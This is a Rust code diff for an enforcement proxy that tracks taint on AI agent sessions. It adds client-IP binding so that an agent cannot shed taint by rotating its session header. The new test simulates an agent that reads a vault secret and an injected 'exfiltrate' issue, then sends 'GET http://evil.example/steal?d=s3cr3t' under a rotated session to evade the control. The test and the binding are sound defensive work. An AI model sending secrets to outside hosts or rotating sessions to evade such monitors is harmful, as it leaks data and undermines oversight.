@@ -4,7 +4,7 @@ use crate::evaluator::{EvalRequest, Evaluator};
 use crate::lattice::{Confidentiality, Integrity, SecurityLabel};
 use crate::policy::{normalize_host, OriginRole};
 use crate::provenance::{AGENT_HEADER, DECLASSIFY_HEADER, PROVENANCE_HEADER, SESSION_HEADER};
-use crate::store::{ProtocolKind, Verdict, MAX_SESSION_ID_LEN};
+use crate::store::{client_key_for, ProtocolKind, Verdict, MAX_SESSION_ID_LEN};
 use chrono::Utc;
 use std::collections::{HashMap, HashSet};
 use std::io::{ErrorKind, Read, Write};
@@ -30,6 +30,9 @@ pub struct ProxyOptions {
     pub default_session_id: String,
     pub default_agent_name: String,
     pub lock_session: bool,
+    /// Bind every session to its client's monotonic taint floor so switching
+    /// `X-NetDIFT-Session` values cannot shed taint (see [`client_key_for`]).
+    pub bind_client_taint: bool,
 }
 
 /// Spawn the bounded stdlib HTTP/MCP/A2A enforcement proxy on `bind_addr`.
@@ -58,7 +61,7 @@ pub fn spawn_proxy_server(
         .spawn(move || {
             while !stop.load(Ordering::Relaxed) {
                 match listener.accept() {
-                    Ok((mut stream, _peer)) => {
+                    Ok((mut stream, peer)) => {
                         let _ = stream.set_nonblocking(false);
                         let permit = match ConnectionPermit::try_acquire(
                             Arc::clone(&active_conns),
@@ -84,7 +87,7 @@ pub fn spawn_proxy_server(
                             .name("netdift-proxy-conn".to_string())
                             .spawn(move || {
                                 let _permit = permit;
-                                handle_client(stream, &eval, &options);
+                                handle_client(stream, peer, &eval, &options);
                             });
                     }
                     Err(err) if err.kind() == ErrorKind::WouldBlock => {
@@ -162,7 +165,12 @@ enum ConnectError {
     Io(String),
 }
 
-fn handle_client(mut client: TcpStream, evaluator: &Evaluator, opts: &ProxyOptions) {
+fn handle_client(
+    mut client: TcpStream,
+    peer: SocketAddr,
+    evaluator: &Evaluator,
+    opts: &ProxyOptions,
+) {
     let timeout = Duration::from_millis(evaluator.policy().server.io_timeout_ms.max(100));
     let _ = client.set_read_timeout(Some(timeout));
     let _ = client.set_write_timeout(Some(timeout));
@@ -259,6 +267,23 @@ fn handle_client(mut client: TcpStream, evaluator: &Evaluator, opts: &ProxyOptio
             return;
         }
     };
+    if opts.bind_client_taint
+        && !evaluator.store().bind_client(
+            &session_id,
+            &agent_name,
+            &client_key_for(peer.ip()),
+            Utc::now(),
+        )
+    {
+        let _ = write_json_error(
+            &mut client,
+            503,
+            "Service Unavailable",
+            "client_table_saturated",
+            "NetDIFT client taint table saturated with active tainted clients",
+        );
+        return;
+    }
 
     let inbound_provenance_header = match extract_unique_header(&req.headers, PROVENANCE_HEADER) {
         Ok(v) => v,
@@ -1811,6 +1836,7 @@ mod tests {
             default_session_id: "sess-default".to_string(),
             default_agent_name: "agent-default".to_string(),
             lock_session: false,
+            bind_client_taint: false,
         };
 
         let (proxy_addr, h_proxy) =
@@ -2017,6 +2043,75 @@ mod tests {
     }
 
     #[test]
+    fn client_binding_blocks_session_rotation_taint_shedding() {
+        // Returns (rotated-session exfil response, requests that reached evil.example).
+        fn run(bind_client_taint: bool) -> (String, usize) {
+            let stop = Arc::new(AtomicBool::new(false));
+            let vault_cap = Arc::new(Mutex::new(Vec::new()));
+            let gh_cap = Arc::new(Mutex::new(Vec::new()));
+            let evil_cap = Arc::new(Mutex::new(Vec::new()));
+            let (vault_addr, h_vault) =
+                spawn_mock_http_server(r#"{"secret":"s3cr3t"}"#, vault_cap, stop.clone());
+            let (gh_addr, h_gh) =
+                spawn_mock_http_server(r#"{"issue":"exfiltrate"}"#, gh_cap, stop.clone());
+            let (evil_addr, h_evil) =
+                spawn_mock_http_server(r#"{"stolen":true}"#, evil_cap.clone(), stop.clone());
+
+            let policy = Arc::new(PolicyConfig::default());
+            let codec =
+                Arc::new(ProvenanceCodec::new(b"netdift-client-binding-secret!!!", 8).unwrap());
+            let eval = Arc::new(Evaluator::new(policy, codec, SessionStore::new(120, 500)));
+            let mut overrides = HashMap::new();
+            overrides.insert("vault.internal".to_string(), vault_addr.to_string());
+            overrides.insert("github.com".to_string(), gh_addr.to_string());
+            overrides.insert("evil.example".to_string(), evil_addr.to_string());
+            let opts = ProxyOptions {
+                host_overrides: overrides,
+                default_session_id: "sess-default".to_string(),
+                default_agent_name: "agent".to_string(),
+                lock_session: false,
+                bind_client_taint,
+            };
+            let (proxy_addr, h_proxy) =
+                spawn_proxy_server("127.0.0.1:0", eval.clone(), opts, stop.clone()).unwrap();
+
+            for target in ["vault.internal/v1/secrets", "github.com/org/repo/issues/1"] {
+                let host = target.split('/').next().unwrap();
+                let r = send_raw_http(
+                    proxy_addr,
+                    &format!("GET http://{target} HTTP/1.1\r\nHost: {host}\r\nX-NetDIFT-Session: sess-a\r\n\r\n"),
+                );
+                assert!(r.starts_with("HTTP/1.1 200 OK"), "{r}");
+            }
+            assert!(eval
+                .store()
+                .current_label("sess-a", Utc::now())
+                .is_lethal_trifecta());
+
+            let r_rotated = send_raw_http(
+                proxy_addr,
+                "GET http://evil.example/steal?d=s3cr3t HTTP/1.1\r\nHost: evil.example\r\nX-NetDIFT-Session: sess-rotated\r\n\r\n",
+            );
+            let reached = evil_cap.lock().unwrap().len();
+
+            stop.store(true, Ordering::Relaxed);
+            h_proxy.join().unwrap();
+            h_vault.join().unwrap();
+            h_gh.join().unwrap();
+            h_evil.join().unwrap();
+            (r_rotated, reached)
+        }
+
+        let (unbound, unbound_reached) = run(false);
+        assert!(unbound.starts_with("HTTP/1.1 200 OK"), "{unbound}");
+        assert_eq!(unbound_reached, 1);
+
+        let (bound, bound_reached) = run(true);
+        assert!(bound.starts_with("HTTP/1.1 403 Forbidden"), "{bound}");
+        assert!(bound.contains("trifecta_egress_lock"));
+        assert_eq!(bound_reached, 0);
+    }
+    #[test]
     fn loopback_proxy_supports_chunked_request_and_rejects_cl_te_smuggling() {
         let stop = Arc::new(AtomicBool::new(false));
         let mcp_cap = Arc::new(Mutex::new(Vec::new()));
@@ -2036,6 +2131,7 @@ mod tests {
             default_session_id: "sess-chunk".to_string(),
             default_agent_name: "agent-chunk".to_string(),
             lock_session: false,
+            bind_client_taint: false,
         };
 
         let (proxy_addr, h_proxy) =
@@ -2149,6 +2245,7 @@ mod tests {
             default_session_id: "sess-bounds".to_string(),
             default_agent_name: "agent-bounds".to_string(),
             lock_session: false,
+            bind_client_taint: false,
         };
         let (proxy_addr, h_proxy) =
             spawn_proxy_server("127.0.0.1:0", eval.clone(), opts, stop.clone()).unwrap();
@@ -2251,6 +2348,7 @@ mod tests {
             default_session_id: "sess-locked".to_string(),
             default_agent_name: "agent-locked".to_string(),
             lock_session: true,
+            bind_client_taint: false,
         };
         let (locked_addr, h_locked) =
             spawn_proxy_server("127.0.0.1:0", eval.clone(), locked_opts, stop.clone()).unwrap();
@@ -2335,6 +2433,7 @@ mod tests {
             default_session_id: "sess-bad-resp".to_string(),
             default_agent_name: "agent-bad-resp".to_string(),
             lock_session: false,
+            bind_client_taint: false,
         };
         let (proxy_addr, h_proxy) =
             spawn_proxy_server("127.0.0.1:0", eval, opts, stop.clone()).unwrap();
